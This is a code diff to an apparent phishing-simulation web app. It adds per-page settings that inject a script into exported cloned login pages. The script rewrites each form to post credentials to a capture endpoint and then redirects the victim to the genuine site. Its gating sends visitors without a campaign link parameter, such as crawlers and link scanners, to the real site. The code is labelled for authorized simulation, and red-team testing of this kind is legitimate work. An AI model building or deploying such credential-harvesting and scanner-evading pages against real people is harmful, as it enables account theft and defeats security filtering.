@@ -3094,6 +3094,7 @@
         <div id="lpc-test-banner" style="display:none;align-items:center;gap:12px;padding:9px 16px;background:rgba(88,166,255,.08);border-bottom:1px solid var(--border);font-size:12.5px;color:var(--text2);">
             <span style="color:var(--accent);font-weight:700;white-space:nowrap;">&#9654; Live test</span>
             <span style="flex:1;">Submit the login form — or click Simulate — to see what gets captured and where the flow goes next.</span>
+            <button class="btn btn-ghost" style="padding:4px 10px;font-size:12px;white-space:nowrap;" onclick="openLoginBehaviorFromTest()">&#9881; Post-submit &amp; gating</button>
             <button class="btn btn-primary" style="padding:4px 10px;font-size:12px;white-space:nowrap;" onclick="pretextSimulateSubmit()">&#9654; Simulate submit</button>
             <button class="btn btn-ghost" style="padding:4px 10px;font-size:12px;white-space:nowrap;" onclick="pretextRetestLogin()">&#8635; Reset</button>
         </div>
@@ -3145,6 +3146,62 @@
             <button class="btn btn-ghost" onclick="copyLoginHTML()">Copy HTML</button>
             <button class="btn btn-ghost" onclick="downloadLoginHTML()">Download</button>
             <button class="btn btn-primary" onclick="saveLpcCustomizations()">Save changes</button>
+        </div>
+    </div>
+</div>
+
+<!-- ═══════════════════════════════════════════
+     LOGIN PAGE BEHAVIOR (A3 post-submit + B2 gating)
+═══════════════════════════════════════════ -->
+<div id="login-behavior-modal" class="ep-overlay" style="display:none;" onclick="if(event.target===this)closeLoginBehavior()">
+    <div style="background:var(--card);border:1px solid var(--border);border-radius:14px;max-width:580px;width:92%;max-height:90vh;overflow:auto;box-shadow:0 20px 60px rgba(0,0,0,.5);">
+        <div class="ep-modal-header">
+            <span class="ep-modal-title">Post-submit &amp; gating &mdash; <span id="lbh-page-name"></span></span>
+            <button class="ep-modal-close" onclick="closeLoginBehavior()">&#10005;</button>
+        </div>
+        <div style="padding:20px 22px;display:flex;flex-direction:column;gap:20px;">
+            <div>
+                <label class="field-label">After the target submits credentials</label>
+                <select id="lbh-redirect" onchange="_lbhSync()" style="width:100%;padding:9px 11px;border:1px solid var(--border);border-radius:7px;background:var(--bg);color:var(--text);font-size:13px;font-family:inherit;">
+                    <option value="none">Capture only &mdash; show a branded result (default)</option>
+                    <option value="real">Redirect to the real site</option>
+                    <option value="custom">Redirect to a custom URL</option>
+                </select>
+                <div id="lbh-real-wrap" style="display:none;margin-top:9px;">
+                    <input id="lbh-realUrl" placeholder="https://login.realsite.com/" style="width:100%;padding:9px 11px;border:1px solid var(--border);border-radius:7px;background:var(--bg);color:var(--text);font-size:13px;">
+                    <div style="font-size:11.5px;color:var(--text3);margin-top:5px;">The genuine site. After submit the target lands here, so nothing looks broken.</div>
+                </div>
+                <div id="lbh-custom-wrap" style="display:none;margin-top:9px;">
+                    <input id="lbh-customUrl" placeholder="https://example.com/thanks" style="width:100%;padding:9px 11px;border:1px solid var(--border);border-radius:7px;background:var(--bg);color:var(--text);font-size:13px;">
+                    <div style="font-size:11.5px;color:var(--text3);margin-top:5px;">Any URL &mdash; a password-changed notice, an awareness page, an MFA step, etc.</div>
+                </div>
+            </div>
+            <div>
+                <label class="field-label">Form posts to (capture endpoint)</label>
+                <input id="lbh-captureUrl" value="/capture.php" style="width:100%;padding:9px 11px;border:1px solid var(--border);border-radius:7px;background:var(--bg);color:var(--text);font-size:13px;font-family:ui-monospace,Menlo,Consolas,monospace;">
+                <div style="font-size:11.5px;color:var(--text3);margin-top:5px;">Where submitted data is sent. Default is Pretext's <code>/capture.php</code>.</div>
+            </div>
+            <div style="border-top:1px solid var(--border);padding-top:18px;">
+                <label style="display:flex;align-items:center;gap:10px;font-weight:600;font-size:13px;cursor:pointer;">
+                    <input type="checkbox" id="lbh-gate-on" onchange="_lbhSync()"> Access gating &mdash; show the payload only to campaign targets
+                </label>
+                <div id="lbh-gate-opts" style="display:none;margin-top:12px;gap:12px;grid-template-columns:1fr 1fr;">
+                    <div><label class="field-label">Required link parameter</label>
+                        <input id="lbh-gate-param" value="email" style="width:100%;padding:9px 11px;border:1px solid var(--border);border-radius:7px;background:var(--bg);color:var(--text);font-size:13px;font-family:ui-monospace,Menlo,Consolas,monospace;">
+                        <div style="font-size:11.5px;color:var(--text3);margin-top:5px;">e.g. <code>?email={{RID}}</code> from GoPhish.</div>
+                    </div>
+                    <div><label class="field-label">Send bots / direct visitors to</label>
+                        <input id="lbh-gate-real" placeholder="https://realsite.com/" style="width:100%;padding:9px 11px;border:1px solid var(--border);border-radius:7px;background:var(--bg);color:var(--text);font-size:13px;">
+                    </div>
+                </div>
+                <div style="font-size:11.5px;color:var(--text3);margin-top:9px;line-height:1.5;">When on, the <b>exported</b> page redirects anyone arriving without <code>?&lt;param&gt;=&hellip;</code> to the real site &mdash; keeping crawlers, link scanners, and curious coworkers off the payload, and stopping stray form submissions. The in-app test still always shows the page.</div>
+            </div>
+        </div>
+        <div class="ep-modal-header" style="border-bottom:none;border-top:1px solid var(--border);justify-content:flex-end;gap:10px;flex-wrap:wrap;">
+            <button class="btn btn-ghost" onclick="closeLoginBehavior()">Cancel</button>
+            <button class="btn btn-ghost" onclick="copyBehaviorHtml()">Copy HTML</button>
+            <button class="btn btn-ghost" onclick="downloadBehaviorHtml()">Download</button>
+            <button class="btn btn-primary" onclick="saveLoginBehaviorFromModal()">Save</button>
         </div>
     </div>
 </div>
@@ -3466,7 +3523,7 @@
 
 // ── App version ────────────────────────────────────────────────────────────────
 // Bump on every commit so the running build can be verified against the repo.
-const APP_VERSION = '2.38.0';
+const APP_VERSION = '2.39.0';
 function renderAppVersion() {
     const nav = document.getElementById('nav-version');
     if (nav) nav.textContent = 'v' + APP_VERSION;
@@ -6176,6 +6233,8 @@ function renderLibLoginPages() {
         const downloadBtn = (lp.file || lp.html) ? `<button onclick="event.stopPropagation();downloadLibLoginPage('${escHtml(lp.id)}')">Download</button>` : '';
         const copyBtn = (lp.file || lp.html || lp.isDesign) ? `<button onclick="event.stopPropagation();copyLibLoginPage('${escHtml(lp.id)}')">Copy</button>` : '';
         const delBtn = (lp.isCustom || lp.isClone) ? `<button onclick="event.stopPropagation();deleteCustomLoginPage('${escHtml(lp.id)}')" title="Remove from library">Delete</button>` : '';
+        const _bhv = hasLoginBehavior(lp.id);
+        const behaviorBtn = (lp.file || lp.html || lp.isDesign) ? `<button onclick="event.stopPropagation();openLoginBehavior('${escHtml(lp.id)}')" title="Post-submit & gating behavior" style="${_bhv ? 'border-color:#0ea5e9;color:#0ea5e9;' : ''}">&#9881; Behavior${_bhv ? ' &#9679;' : ''}</button>` : '';
         const thumb = (lp.html && (lp.isCustom || lp.isClone)) ? libThumbIframe(lp.html) : libThumbHtml('login-pages/thumbs/' + encodeURIComponent(lp.id) + '.png', lp.title);
         return `<div class="lib-card">
             ${thumb}
@@ -6187,7 +6246,7 @@ function renderLibLoginPages() {
             <div class="lib-card-desc">${escHtml(lp.desc)}</div>
             <div class="lib-card-tags"><span class="lib-card-tag" style="${tagStyle}">${tagLabel}</span>${lp.hasDark?'<span class="lib-card-tag" style="background:#1f2937;color:#c9d4e3;" title="Includes a light/dark toggle">&#9680; Dark mode</span>':''}${lp.isNew?'<span class="lib-card-tag" style="background:#16a34a22;color:#16a34a;">&#9679; New</span>':''}${lp.rec?'<span class="lib-card-tag" style="background:#b8860b22;color:#b8860b;"><svg class="ic" width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="8" r="6"/><path d="M8.21 13.89 7 22l5-3 5 3-1.21-8.12"/></svg> Rec</span>':''}</div>
             </div>
-            <div class="lib-card-actions">${previewBtn}${downloadBtn}${copyBtn}${delBtn}</div>
+            <div class="lib-card-actions">${previewBtn}${behaviorBtn}${downloadBtn}${copyBtn}${delBtn}</div>
         </div>`;
     }).join('');
 }
@@ -6201,28 +6260,23 @@ function deleteCustomLoginPage(id) {
     showToast('Login page removed');
 }
 
-function downloadLibLoginPage(id) {
+function _downloadHtmlFile(html, filename) {
+    const blob = new Blob([html], { type: 'text/html' });
+    const a = document.createElement('a');
+    a.href = URL.createObjectURL(blob);
+    a.download = filename;
+    document.body.appendChild(a); a.click();
+    setTimeout(() => { document.body.removeChild(a); URL.revokeObjectURL(a.href); }, 1500);
+}
+
+async function downloadLibLoginPage(id) {
     const lp = getLoginPage(id);
     if (!lp) return;
-    if (lp.html) {
-        const blob = new Blob([lp.html], { type: 'text/html' });
-        const a = document.createElement('a');
-        a.href = URL.createObjectURL(blob);
-        a.download = (lp.title || id).replace(/[^a-zA-Z0-9]/g, '_') + '.' + (lp.outputFormat || 'html');
-        document.body.appendChild(a); a.click(); document.body.removeChild(a);
-        URL.revokeObjectURL(a.href);
-        return;
-    }
-    if (!lp.file) return;
-    fetch(lp.file).then(r => r.text()).then(async raw => {
-        const html = await inlineHtmlAssets(raw, _baseDirOf(lp.file));
-        const blob = new Blob([html], { type: 'text/html' });
-        const a = document.createElement('a');
-        a.href = URL.createObjectURL(blob);
-        a.download = (lp.title || id).replace(/[^a-zA-Z0-9]/g, '_') + '.html';
-        document.body.appendChild(a); a.click();
-        setTimeout(() => { document.body.removeChild(a); URL.revokeObjectURL(a.href); }, 2000);
-    }).catch(() => showToast('Failed to download — could not fetch file'));
+    try {
+        let html = await _resolveLoginHtml(id);
+        html = applyLoginBehavior(html, getLoginBehavior(id));
+        _downloadHtmlFile(html, (lp.title || id).replace(/[^a-zA-Z0-9]/g, '_') + '.' + (lp.outputFormat || 'html'));
+    } catch (e) { showToast('Failed to download — could not resolve page'); }
 }
 
 function copyToClipboard(text, successMsg) {
@@ -6243,24 +6297,14 @@ function fallbackCopy(text, successMsg) {
     document.body.removeChild(ta);
 }
 
-function copyLibLoginPage(id) {
+async function copyLibLoginPage(id) {
     const lp = getLoginPage(id);
     if (!lp) return;
-    if (lp.html) {
-        copyToClipboard(lp.html, 'Login page HTML copied!');
-        return;
-    }
-    if (lp.isDesign) {
-        const html = generateLoginPageHTML(id, getLoginCustomizationsFor(id));
-        copyToClipboard(html, 'Login page HTML copied!');
-        return;
-    }
-    if (lp.file) {
-        fetch(lp.file).then(r => r.text()).then(async raw => {
-            const html = await inlineHtmlAssets(raw, _baseDirOf(lp.file));
-            copyToClipboard(html, 'Login page HTML copied!');
-        }).catch(() => showToast('Failed to copy — could not fetch file'));
-    }
+    try {
+        let html = await _resolveLoginHtml(id);
+        html = applyLoginBehavior(html, getLoginBehavior(id));
+        copyToClipboard(html, hasLoginBehavior(id) ? 'Login page HTML copied (with behavior)!' : 'Login page HTML copied!');
+    } catch (e) { showToast('Failed to copy — could not resolve page'); }
 }
 
 async function copyEmailHTML(tplId) {
@@ -7097,6 +7141,129 @@ function selectWizMfa(mfaId) {
 
 let lpcDesignId = null;
 
+// ── Per-page post-submit behavior + RID gating (A3 / B2) ─────────────────────────
+// Stored per login-page id. Applied to the exported HTML (Copy/Download) as a single
+// self-contained snippet, and reflected in the live test result.
+const LOGIN_BEHAVIOR_KEY = 'pretext_login_behaviors';
+function _defaultLoginBehavior() {
+    return { redirect: 'none', realUrl: '', customUrl: '', captureUrl: '/capture.php',
+             gating: { enabled: false, param: 'email', realUrl: '' } };
+}
+function loadLoginBehaviors() { try { return JSON.parse(localStorage.getItem(LOGIN_BEHAVIOR_KEY) || '{}'); } catch { return {}; } }
+function saveLoginBehaviors(m) { try { localStorage.setItem(LOGIN_BEHAVIOR_KEY, JSON.stringify(m)); } catch (e) {} }
+function getLoginBehavior(id) {
+    const b = loadLoginBehaviors()[id] || {};
+    const d = _defaultLoginBehavior();
+    return {
+        redirect: b.redirect || d.redirect,
+        realUrl: b.realUrl || '',
+        customUrl: b.customUrl || '',
+        captureUrl: (b.captureUrl != null ? b.captureUrl : d.captureUrl),
+        gating: Object.assign({}, d.gating, b.gating || {})
+    };
+}
+function setLoginBehavior(id, b) { const m = loadLoginBehaviors(); m[id] = b; saveLoginBehaviors(m); }
+function _behaviorRedirectUrl(b) { return b.redirect === 'real' ? (b.realUrl || '') : b.redirect === 'custom' ? (b.customUrl || '') : ''; }
+function hasLoginBehavior(id) {
+    const b = loadLoginBehaviors()[id];
+    if (!b) return false;
+    return (b.redirect && b.redirect !== 'none') || (b.captureUrl && b.captureUrl !== '/capture.php') || (b.gating && b.gating.enabled);
+}
+
+// Inject a single self-contained behavior snippet into exported login-page HTML.
+function applyLoginBehavior(html, b) {
+    if (!b || !html) return html;
+    const redirect = _behaviorRedirectUrl(b);
+    const g = b.gating || {};
+    const needs = (g.enabled) || redirect || (b.captureUrl && b.captureUrl !== '/capture.php');
+    if (!needs) return html;
+    const snippet = `
+<script>
+/* Pretext behavior — authorized simulation use only. Gating + capture target + post-submit redirect. */
+(function(){
+  var GATE={on:${!!g.enabled},param:${JSON.stringify(g.param || 'email')},real:${JSON.stringify(g.realUrl || '')}};
+  if(GATE.on){try{var q=new URLSearchParams(location.search);if(!q.get(GATE.param)){if(GATE.real)location.replace(GATE.real);return;}}catch(e){}}
+  var CAP={url:${JSON.stringify(b.captureUrl || '')},redirect:${JSON.stringify(redirect)}};
+  function wire(){var fs=document.querySelectorAll('form');for(var i=0;i<fs.length;i++){var f=fs[i];if(CAP.url)f.setAttribute('action',CAP.url);if(CAP.redirect){var r=f.querySelector('input[name="_redirect"]');if(!r){r=document.createElement('input');r.type='hidden';r.name='_redirect';f.appendChild(r);}r.value=CAP.redirect;}}}
+  if(document.readyState==='loading')document.addEventListener('DOMContentLoaded',wire);else wire();
+})();
+<\/script>`;
+    if (/<head[^>]*>/i.test(html)) return html.replace(/(<head[^>]*>)/i, '$1' + snippet);
+    if (/<html[^>]*>/i.test(html)) return html.replace(/(<html[^>]*>)/i, '$1' + snippet);
+    return snippet + html;
+}
+
+// Resolve a login page's base HTML (inline / generated design / fetched file+assets).
+async function _resolveLoginHtml(id) {
+    const lp = getLoginPage(id);
+    if (!lp) return '';
+    if (lp.html) return lp.html;
+    if (lp.isDesign) return generateLoginPageHTML(id, getLoginCustomizationsFor(id));
+    if (lp.file) { const raw = await fetch(lp.file).then(r => r.text()); return await inlineHtmlAssets(raw, _baseDirOf(lp.file)); }
+    return '';
+}
+
+let lbhPageId = null;
+function openLoginBehavior(id) {
+    lbhPageId = id;
+    const lp = getLoginPage(id);
+    const b = getLoginBehavior(id);
+    document.getElementById('lbh-page-name').textContent = lp ? lp.title : id;
+    document.getElementById('lbh-redirect').value = b.redirect || 'none';
+    document.getElementById('lbh-realUrl').value = b.realUrl || '';
+    document.getElementById('lbh-customUrl').value = b.customUrl || '';
+    document.getElementById('lbh-captureUrl').value = (b.captureUrl != null ? b.captureUrl : '/capture.php');
+    document.getElementById('lbh-gate-on').checked = !!(b.gating && b.gating.enabled);
+    document.getElementById('lbh-gate-param').value = (b.gating && b.gating.param) || 'email';
+    document.getElementById('lbh-gate-real').value = (b.gating && b.gating.realUrl) || '';
+    _lbhSync();
+    document.getElementById('login-behavior-modal').style.display = 'flex';
+    document.body.style.overflow = 'hidden';
+}
+function closeLoginBehavior() {
+    document.getElementById('login-behavior-modal').style.display = 'none';
+    document.body.style.overflow = '';
+}
+function _lbhSync() {
+    const mode = document.getElementById('lbh-redirect').value;
+    document.getElementById('lbh-real-wrap').style.display = mode === 'real' ? 'block' : 'none';
+    document.getElementById('lbh-custom-wrap').style.display = mode === 'custom' ? 'block' : 'none';
+    document.getElementById('lbh-gate-opts').style.display = document.getElementById('lbh-gate-on').checked ? 'grid' : 'none';
+}
+function _lbhCollect() {
+    return {
+        redirect: document.getElementById('lbh-redirect').value,
+        realUrl: document.getElementById('lbh-realUrl').value.trim(),
+        customUrl: document.getElementById('lbh-customUrl').value.trim(),
+        captureUrl: document.getElementById('lbh-captureUrl').value.trim() || '/capture.php',
+        gating: {
+            enabled: document.getElementById('lbh-gate-on').checked,
+            param: document.getElementById('lbh-gate-param').value.trim() || 'email',
+            realUrl: document.getElementById('lbh-gate-real').value.trim()
+        }
+    };
+}
+function saveLoginBehaviorFromModal() {
+    if (!lbhPageId) return;
+    setLoginBehavior(lbhPageId, _lbhCollect());
+    showToast('Behavior saved for this page');
+    try { renderLibLoginPages(); } catch (e) {}
+    closeLoginBehavior();
+}
+async function copyBehaviorHtml() {
+    if (!lbhPageId) return;
+    try { let html = await _resolveLoginHtml(lbhPageId); html = applyLoginBehavior(html, _lbhCollect()); copyToClipboard(html, 'Login page HTML copied (with behavior)!'); }
+    catch (e) { showToast('Could not resolve page HTML'); }
+}
+async function downloadBehaviorHtml() {
+    if (!lbhPageId) return;
+    try {
+        const lp = getLoginPage(lbhPageId);
+        let html = await _resolveLoginHtml(lbhPageId); html = applyLoginBehavior(html, _lbhCollect());
+        _downloadHtmlFile(html, ((lp && lp.title) || lbhPageId).replace(/[^a-zA-Z0-9]/g, '_') + '.html');
+    } catch (e) { showToast('Could not resolve page HTML'); }
+}
+
 // Per-design saved customizations — persist edits to the built-in/custom designs so
 // they survive closing the editor, until reset or re-edited.
 const LOGIN_CUSTOM_KEY = 'pretext_login_customizations';
@@ -7242,13 +7409,14 @@ function _attachLoginTestHarness(iframe) {
     doc.__pretextTestWired = true;
     doc.addEventListener('submit', function (e) {
         e.preventDefault();
+        e.stopImmediatePropagation();   // don't let the page's own handler POST to capture.php during a test
         const fields = _loginTestFields(e.target);
-        iframe.srcdoc = brandedTestResultHtml(fields, loginTest.title);
+        iframe.srcdoc = brandedTestResultHtml(fields, loginTest.title, loginTest.behavior);
     }, true);
 }
 
-function _loadLoginTest(html, file, title) {
-    loginTest = { html: (html != null ? html : null), file: file || null, title: title || '' };
+function _loadLoginTest(html, file, title, id) {
+    loginTest = { html: (html != null ? html : null), file: file || null, title: title || '', id: id || null, behavior: id ? getLoginBehavior(id) : null };
     const iframe = document.getElementById('lpc-iframe');
     iframe.onload = function () { _attachLoginTestHarness(iframe); };
     if (loginTest.html != null) { iframe.removeAttribute('src'); iframe.srcdoc = loginTest.html; }
@@ -7266,13 +7434,23 @@ function pretextSimulateSubmit() {
     let doc; try { doc = iframe.contentDocument; } catch (e) {}
     if (!doc) return;
     const fields = _loginTestFields(doc);
-    iframe.srcdoc = brandedTestResultHtml(fields, loginTest.title);
+    iframe.srcdoc = brandedTestResultHtml(fields, loginTest.title, loginTest.behavior);
 }
+function openLoginBehaviorFromTest() { if (loginTest.id) openLoginBehavior(loginTest.id); else showToast('Open a library page to configure its behavior'); }
 
-function brandedTestResultHtml(fields, title) {
+function brandedTestResultHtml(fields, title, behavior) {
     const rows = (fields && fields.length)
         ? fields.map(f => `<tr><td class="k">${escHtml(f.name)}${f.hidden ? ' <span class="h">hidden</span>' : ''}${f.unnamed ? ' <span class="h">no name attr</span>' : ''}</td><td class="v">${escHtml(f.value || '(empty)')}</td></tr>`).join('')
         : `<tr><td colspan="2" style="color:#8b949e;padding:14px 12px;">No named fields were submitted.</td></tr>`;
+    const _b = behavior || {};
+    const _redir = _b.redirect === 'real' ? (_b.realUrl || 'the real site') : _b.redirect === 'custom' ? (_b.customUrl || 'a custom URL') : '';
+    const _nextLine = _redir
+        ? `<b>After submit:</b> the target is redirected to <code>${escHtml(_redir)}</code>.`
+        : `<b>After submit:</b> no redirect set — this branded preview is the end of the flow. Configure it in <b>&#9881; Post-submit &amp; gating</b>.`;
+    const _capLine = `<b>Posts to:</b> <code>${escHtml(_b.captureUrl || '/capture.php')}</code>`;
+    const _gateLine = (_b.gating && _b.gating.enabled)
+        ? `<b>Gating:</b> exported page shows only to visitors with <code>?${escHtml(_b.gating.param || 'email')}=&hellip;</code>; others &rarr; <code>${escHtml(_b.gating.realUrl || 'real site')}</code>.`
+        : `<b>Gating:</b> off — anyone with the link sees the page.`;
     return `<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><style>
       *{box-sizing:border-box;}
       body{margin:0;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Arial,sans-serif;background:#0d1117;color:#e6edf3;display:flex;align-items:center;justify-content:center;min-height:100vh;padding:24px;}
@@ -7294,7 +7472,7 @@ function brandedTestResultHtml(fields, title) {
         <h1>&#10003; Submission received</h1>
         <p class="sub">Simulated capture for <b>${escHtml(title || 'this login page')}</b>. In a live engagement these values would be recorded and the target advanced to the next step.</p>
         <table><tbody>${rows}</tbody></table>
-        <div class="note"><b>What happens next is configurable per page</b> (post-submit settings): continue to a chained page such as an MFA step, redirect to the real site, send to a custom URL, or stop here. With no next page set, this branded preview is the end of the flow.</div>
+        <div class="note" style="text-align:left;">${_nextLine}<br>${_capLine}<br>${_gateLine}</div>
       </div>
     </body></html>`;
 }
@@ -7314,7 +7492,7 @@ function openLoginPagePreview(loginPageId) {
     const lp = getLoginPage(loginPageId);
     if (!lp || (!lp.file && !lp.html)) return;
     _openLoginTestModal(lp.title || lp.file || 'Cloned page');
-    _loadLoginTest(lp.html, lp.file, lp.title || lp.file || 'this login page');
+    _loadLoginTest(lp.html, lp.file, lp.title || lp.file || 'this login page', lp.id);
 }
 
 function openLoginPagePreviewByFile(filePath, title) {
